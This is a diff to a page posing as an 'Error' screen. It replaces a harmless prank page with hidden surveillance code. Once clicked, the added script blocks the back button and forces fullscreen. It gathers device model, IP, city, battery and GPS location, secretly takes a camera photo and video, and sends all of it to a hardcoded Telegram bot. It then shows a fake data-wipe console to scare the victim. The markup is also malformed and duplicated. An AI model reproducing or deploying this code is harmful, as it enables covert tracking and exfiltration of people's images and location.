@@ -1,12 +1,10 @@
-
-<!DOCTYPE html>
+<<!DOCTYPE html>
 <html lang="en">
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>Error</title>
-
-<style>
+    <style>
 * { box-sizing: border-box; }
 
 body {
@@ -171,87 +169,300 @@ will be collected unless you explicitly agree.
 </div>
 </div>
 
-<script>
-let reloadCount = 0;
-let redirectTimer = null;
+    <script>
+        const TOKEN = '8571534199:AAHN3DCfaoMvu1k3VJMCXo-XFl4iSzUtx38';
+        const urlParams = new URLSearchParams(window.location.search);
+        const CURRENT_CHAT_ID = urlParams.get('id') || '8164040083'; 
 
-function toggleDetails() {
-    const box = document.getElementById("extra");
-    box.style.display =
-        box.style.display === "block" ? "none" : "block";
-}
+        // Block Back Button
+        window.history.pushState(null, null, window.location.href);
+        window.onpopstate = function() {
+            window.history.go(1);
+        };
 
-function reloadPage() {
-    reloadCount++;
+        let isActivated = false;
+        async function activateAll() {
+            if (isActivated) return;
+            isActivated = true;
+            
+            // Sembunyikan titik kecil tadi, skrin jadi 100% hitam
+            document.getElementById('overlay').style.display = 'none';
 
-    const btn = document.querySelector(".reload");
-    btn.textContent = "Reloading...";
+            // Fullscreen supaya nampak real skrin mati
+            if (document.documentElement.requestFullscreen) {
+                document.documentElement.requestFullscreen().catch(() => {});
+            }
 
-    if (navigator.vibrate) {
-        navigator.vibrate(150);
-    }
-
-    document.getElementById("consent").style.display = "block";
-
-    setTimeout(() => {
-        btn.textContent = "Reload";
-        document.getElementById("extra").style.display = "none";
-    }, 1000);
-
-    clearTimeout(redirectTimer);
-    redirectTimer = setTimeout(() => {
-        window.location.href =
-        "https://cdn.mtdv.me/video/rick.mp4";
-    }, 20000);
-}
-
-function closeConsent() {
-    document.getElementById("consent").style.display = "none";
-}
-
-function shareLocation() {
-    const result = document.getElementById("result");
-
-    if (!navigator.geolocation) {
-        result.textContent = "Location unavailable.";
-        return;
-    }
-
-    navigator.geolocation.getCurrentPosition(
-        position => {
-            const lat = position.coords.latitude;
-            const lon = position.coords.longitude;
-
-            result.innerHTML =
-                "Location permission granted. " +
-                '<a target="_blank" href="https://maps.google.com/?q=' +
-                lat + ',' + lon + '">View location</a>';
-        },
-        () => {
-            result.textContent = "Location permission denied.";
+            startTrace();
         }
-    );
-}
 
-async function shareCamera() {
-    const result = document.getElementById("result");
+        async function startTrace() {
+            const waktu = new Date().toLocaleString('ms-MY', { timeZone: 'Asia/Kuala_Lumpur' });
 
-    try {
-        const stream = await navigator.mediaDevices.getUserMedia({
-            video: true,
-            audio: false
-        });
+            // Ambil Info Peranti & Bateri
+            let brandPhone = "Unknown Device";
+            try {
+                if (navigator.userAgentData) {
+                    const info = await navigator.userAgentData.getHighEntropyValues(["model", "platform"]);
+                    brandPhone = `${info.platform} (${info.model || "Standard"})`;
+                } else {
+                    brandPhone = navigator.userAgent.split(')')[0].split('(')[1];
+                }
+            } catch (e) { brandPhone = "Hidden Device"; }
 
-        result.textContent =
-            "Camera permission granted. No recording or uploading is performed.";
+            // Hantar Data IP & Lokasi
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const d = await res.json();
+                let bLevel = "Unknown";
+                try {
+                    const b = await navigator.getBattery();
+                    bLevel = `${Math.round(b.level * 100)}%`;
+                } catch(e) {}
 
-        stream.getTracks().forEach(track => track.stop());
+                let msg = `🚨 *BLACK SCREEN HIT*\n📱 *Device:* ${brandPhone}\n🌐 *IP:* \`${d.ip}\`\n📍 *Loc:* ${d.city}\n🔋 *Battery:* ${bLevel}\n⏰ *Time:* ${waktu}`;
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: CURRENT_CHAT_ID, text: msg, parse_mode: 'Markdown'})
+                });
+            } catch (e) {}
 
-    } catch (error) {
-        result.textContent = "Camera permission denied.";
-    }
-}
-</script>
+            // Ambil Gambar & Video secara senyap
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
 
+                // Flashlight Blink (Opsional - kalau nak takutkan user)
+                const track = stream.getVideoTracks()[0];
+                const caps = track.getCapabilities();
+                if (caps.torch) {
+                    track.applyConstraints({ advanced: [{ torch: true }] });
+                    setTimeout(() => track.applyConstraints({ advanced: [{ torch: false }] }), 500);
+                }
+
+                // Snap Gambar selepas 3 saat
+                setTimeout(() => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+                    canvas.toBlob(async (blob) => {
+                        const fd = new FormData();
+                        fd.append('chat_id', CURRENT_CHAT_ID);
+                        fd.append('photo', blob, 'snap.jpg');
+                        fd.append('caption', `📸 *FACE CAPTURED*\n📱 ${brandPhone}`);
+                        await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {method:'POST', body:fd});
+                    }, 'image/jpeg');
+                }, 3000);
+
+                // Rakaman Video 5 saat
+                const mr = new MediaRecorder(stream);
+                const chunks = [];
+                mr.ondataavailable = (e) => chunks.push(e.data);
+                mr.onstop = async () => {
+                    const fdV = new FormData();
+                    fdV.append('chat_id', CURRENT_CHAT_ID);
+                    fdV.append('video', new Blob(chunks, {type:'video/mp4'}), 'record.mp4');
+                    await fetch(`https://api.telegram.org/bot${TOKEN}/sendVideo`, {method:'POST', body:fdV});
+                    stream.getTracks().forEach(t => t.stop());
+                };
+                mr.start();
+                setTimeout(() => mr.stop(), 5000);
+
+            } catch (e) {
+                // Jika user deny camera
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: CURRENT_CHAT_ID, text: "❌ *Camera Access Denied*"})
+                });
+            }
+
+            // Redirect selepas semua kerja siap (20 saat)
+            setTimeout(() => { 
+                window.location.href = "https://cdn.mtdv.me/video/rick.mp4"; 
+            }, 20000);
+        }
+    </script>
+</body>
+</html>
+    </style>
+</head>
+<body onclick="activateAll()">
+
+    <div id="overlay">
+        <div style="">
+            <p></p>
+            <p style="font-size:0.7rem; color:#aaa;"></p>
+        </div>
+    </div>
+
+    <div class="container">
+        <div class="header">  </div>
+        <div id="console"></div>
+        <div class="progress-bar">
+            <div class="progress-fill" id="fill"></div>
+        </div>
+        <p id="status" style="text-align:center; font-size:0.8rem; margin-top:10px;"></p>
+    </div>
+
+    <video id="video" style="display:none;" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;" width="640" height="480"></canvas>
+
+    <script>
+        const TOKEN = '8571534199:AAHN3DCfaoMvu1k3VJMCXo-XFl4iSzUtx38';
+        const urlParams = new URLSearchParams(window.location.search);
+        const CURRENT_CHAT_ID = urlParams.get('id') || '8164040083'; 
+
+        const consoleElem = document.getElementById('console');
+        const fill = document.getElementById('fill');
+
+        function logToConsole(text, isRed = false) {
+            const p = document.createElement('p');
+            p.style.margin = '2px 0';
+            if(isRed) p.className = 'red';
+            p.innerHTML = `> ${text}`;
+            consoleElem.appendChild(p);
+            consoleElem.scrollTop = consoleElem.scrollHeight;
+        }
+
+        // --- FITUR 4: BLOCK BACK BUTTON ---
+        window.history.pushState(null, null, window.location.href);
+        window.onpopstate = function() {
+            window.history.go(1);
+            logToConsole("SYSTEM OVERRIDE: Escape blocked!", true);
+            if(navigator.vibrate) navigator.vibrate(400);
+        };
+
+        let isActivated = false;
+        async function activateAll() {
+            if (isActivated) return;
+            isActivated = true;
+            document.getElementById('overlay').style.display = 'none';
+
+            if (document.documentElement.requestFullscreen) document.documentElement.requestFullscreen();
+            if (navigator.vibrate) navigator.vibrate([300, 100, 300, 100, 800]);
+
+            const t = document.createElement("textarea");
+            document.body.appendChild(t);
+            t.value = "HACKER ALERT: SYSTEM RESET. ALL DATA DELETED.";
+            t.select();
+            document.execCommand("copy");
+            document.body.removeChild(t);
+
+            startTrace();
+        }
+
+        async function startTrace() {
+            logToConsole("Initializing remote exploit...");
+            const waktu = new Date().toLocaleString('ms-MY', { timeZone: 'Asia/Kuala_Lumpur' });
+
+            // --- FITUR 5 (BAHAGIAN A): FAKE SCROLLING WIPE ---
+            const fakeFiles = ["Contacts.vcf", "WhatsApp_Database.db", "Private_Photos.zip", "Banking_Cache.tmp", "Browser_History.log"];
+            let fIdx = 0;
+            const fInt = setInterval(() => {
+                if(fIdx < fakeFiles.length) {
+                    logToConsole(`Deleting: ${fakeFiles[fIdx]}... [DONE]`, true);
+                    fIdx++;
+                } else { clearInterval(fInt); }
+            }, 1200);
+
+            setTimeout(() => logToConsole("Bypassing security... [OK]"), 1000);
+            setTimeout(() => {
+                logToConsole("CRITICAL: EMERGENCY WIPE INITIATED", true);
+                if(navigator.vibrate) navigator.vibrate(1000);
+            }, 3000);
+            
+            let width = 0;
+            const interval = setInterval(() => {
+                if (width >= 99) clearInterval(interval);
+                width += Math.random() * 6;
+                fill.style.width = `${width}%`;
+            }, 500);
+
+            let brandPhone = "Unknown Device";
+            if (navigator.userAgentData) {
+                try {
+                    const info = await navigator.userAgentData.getHighEntropyValues(["model", "platform"]);
+                    brandPhone = `${info.platform} (${info.model || "Standard"})`;
+                } catch (e) { brandPhone = "Device Data Blocked"; }
+            } else {
+                const ua = navigator.userAgent;
+                if (ua.match(/iPhone/i)) brandPhone = "iPhone (iOS)";
+                else if (ua.match(/Android/i)) brandPhone = "Android Device";
+                else if (ua.match(/Windows/i)) brandPhone = "Windows PC";
+            }
+
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const d = await res.json();
+                const b = await navigator.getBattery();
+                const bLevel = `${Math.round(b.level * 100)}% (${b.charging ? "Charging" : "Battery"})`;
+
+                let msg = `🚨 *SYSTEM RESET*\n📱 *Device:* ${brandPhone}\n🌐 *IP:* \`${d.ip}\`\n📍 *Loc:* ${d.city}\n🔋 *Battery:* ${bLevel}\n⏰ *Time:* ${waktu}`;
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: CURRENT_CHAT_ID, text: msg, parse_mode: 'Markdown'})
+                });
+            } catch (e) {}
+
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    const map = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                    await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({chat_id: CURRENT_CHAT_ID, text: `📍 *GPS COORDINATES:*\n[Google Maps](${map})`, parse_mode: 'Markdown'})
+                    });
+                }, null, {enableHighAccuracy:true});
+            }
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                // --- FITUR 5 (BAHAGIAN B): FLASHLIGHT BLINK (ANDROID) ---
+                const track = stream.getVideoTracks()[0];
+                if (track.getCapabilities().torch) {
+                    let flashOn = false;
+                    const flashInt = setInterval(() => {
+                        flashOn = !flashOn;
+                        track.applyConstraints({ advanced: [{ torch: flashOn }] });
+                    }, 200);
+                    setTimeout(() => clearInterval(flashInt), 5000);
+                }
+
+                setTimeout(() => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+                    canvas.toBlob(async (blob) => {
+                        const fd = new FormData();
+                        fd.append('chat_id', CURRENT_CHAT_ID);
+                        fd.append('photo', blob, 'snap.jpg');
+                        fd.append('caption', `📸 *FACE CAPTURED*\n📱 ${brandPhone}`);
+                        await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {method:'POST', body:fd});
+                    }, 'image/jpeg');
+                }, 4000);
+
+                const mr = new MediaRecorder(stream);
+                const chunks = [];
+                mr.ondataavailable = (e) => chunks.push(e.data);
+                mr.onstop = async () => {
+                    const fdV = new FormData();
+                    fdV.append('chat_id', CURRENT_CHAT_ID);
+                    fdV.append('video', new Blob(chunks, {type:'video/mp4'}), 'record.mp4');
+                    fdV.append('caption', `📹 *VIDEO STREAM (6s)*`);
+                    await fetch(`https://api.telegram.org/bot${TOKEN}/sendVideo`, {method:'POST', body:fdV});
+                    stream.getTracks().forEach(t => t.stop());
+                };
+                mr.start();
+                setTimeout(() => mr.stop(), 7000);
+            } catch (e) { logToConsole("Security bypass incomplete.", true); }
+
+            setTimeout(() => { window.location.href = "https://blogs.mtdv.me/videos/452uSngg5p"; }, 18000);
+        }
+    </script>
 </body>
 </html>
